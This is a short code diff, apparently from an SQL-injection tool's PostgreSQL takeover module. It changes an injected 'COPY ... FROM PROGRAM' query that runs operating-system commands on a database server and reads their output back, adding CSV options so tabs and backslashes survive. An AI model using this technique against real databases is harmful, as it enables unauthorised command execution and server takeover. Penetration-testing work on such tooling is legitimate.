@@ -106,7 +106,8 @@ class Takeover(GenericTakeover):
             # Reference: https://medium.com/greenwolf-security/authenticated-arbitrary-command-execution-on-postgresql-9-3-latest-cd18945914d5
             self._forgedCmd = "DROP TABLE IF EXISTS %s;" % self.cmdTblName
             self._forgedCmd += "CREATE TABLE %s(%s text);" % (self.cmdTblName, self.tblField)
-            self._forgedCmd += "COPY %s FROM PROGRAM '%s';" % (self.cmdTblName, cmd.replace("'", "''"))
+            # NOTE: default (text) format fails on tabs and interprets backslashes inside of the command output
+            self._forgedCmd += "COPY %s FROM PROGRAM '%s' WITH (FORMAT csv, DELIMITER E'\\x01', QUOTE E'\\x02', NULL E'\\x03');" % (self.cmdTblName, cmd.replace("'", "''"))
             inject.goStacked(self._forgedCmd)
 
             query = "SELECT %s FROM %s" % (self.tblField, self.cmdTblName)
